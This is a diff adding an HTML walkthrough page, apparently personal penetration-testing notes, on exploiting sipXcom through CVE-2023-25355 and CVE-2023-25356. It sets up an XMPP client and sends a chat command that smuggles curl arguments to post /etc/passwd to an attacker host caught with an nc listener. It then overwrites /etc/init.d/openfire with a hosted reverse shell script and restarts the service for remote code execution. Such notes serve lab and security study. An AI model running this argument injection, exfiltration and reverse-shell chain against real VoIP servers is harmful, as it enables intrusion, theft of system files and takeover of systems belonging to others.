@@ -1,0 +1,76 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Maven+Pro:wght@400..900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="/styles/navBarStyles.css">
+    <link rel="stylesheet" href="/styles/walkthroughs.css">
+        <link href="/styles/prism/prism.css" rel="stylesheet" />
+        <link rel="icon" type="image/x-icon" href="/images/favicon2.png">
+
+    <script src="/styles/prism/prism.js"></script>
+    <title>Minimalist Webpage</title>
+
+</head>
+<body>
+    <div id="navbar-container"></div>
+    <script src="/components/navbar.js"></script>
+
+    <div class="notion-container">
+        <div class="notion-header">
+            <h1>sipxcom (80/TCP 443/TCP)</h1>
+            <p>SipXcom is a VoIP (Voice over IP) platform that provides enterprise-grade communication solutions. It typically runs on ports 80 (HTTP) and 443 (HTTPS).</p>
+        </div>
+        <div class="notion-body">
+            <h2>Exploitation</h2>
+            <ul>
+                <h3>CVE-2023-25355 & CVE-2023-25356 up to 21.04 version</h3>
+                <ul>
+                    <p>I dont normally document exploits but in this case i consider it important due the difficulty to exploit it</p>
+                    <p>First install pidgin which is a popular instant messaging client</p>
+                    <p>Configure the pidgin with the following settings:</p>
+                    <pre><code class="language-bash">Protocol: XMPP
+Username: USERNAME FROM sipxcom
+Domain: SKYLARK
+Resource: IP FROM SIPXCOM SERVER
+Password: PASSWORD FROM sipxcom
+
+ADVANCED tab:
+ 
+Connection security: Use encryption if available
+Connect port: 5222
+Connect server: IP FROM SIPXCOM SERVER
+ 
+PROXY tab:
+ 
+Proxy type: HTTP
+Host: IP OF THE PROXY SERVER
+Port: 3128
+Username: PROXY USERNAME
+Password: PROXY PASSWORD</code></pre>
+
+                <p>Then start a new chat with an active user of the sipxcom and send the following message</p>
+                <pre><code class="language-bash">@call abc -o/tmp/test123 -d @/etc/passwd http://192.168.45.239/abc</code></pre>
+                <p>In order to capture the output from the /etc/passwd we need to start a nc listener just like this:</p>
+                <pre><code class="language-bash">nc -lvp 80</code></pre>
+            </ul>
+            
+            <h3>Admin access to RCE</h3>
+            <ul>
+                <p>Once you have access as an admin user it's time to get the RCE</p>
+                <p>The objective here is to replace the <b>/etc/init.d/openfire</b> with a reverse shell script to do so we need to use the calls previously mentioned</p>
+                <p>First create a <b>openfire.init</b> file and place a bash reverse shell in it. Host the file with a python3 http server</p>
+                <p>Now from the pidgin perform a call to your kali machine requesting that file and replacing the one from the server. Just like this:</p>
+                <pre><code class="language-bash">@call abc -o /tmp/dummy -o /etc/init.d/openfire -X GET http://192.168.45.239/openfire.init -o /tmp/dummy</code></pre>
+                <p>Now go to the admin panel of the sipxcom and navigate to <b>System -> Servers</b></p>
+                <p>Click the created server in that case (pbx.skylark.com). Then click <b>services</b></p>
+                <p>Put a check in <b>IM - XMPP (Openfire)</b> setup a nc listener in order to capture the connection</p>
+                <p>Finally restart the service by clicking in <b>Restart</b></p>
+            </ul>
+        </div>
+    </div>
+</body>
+</html>
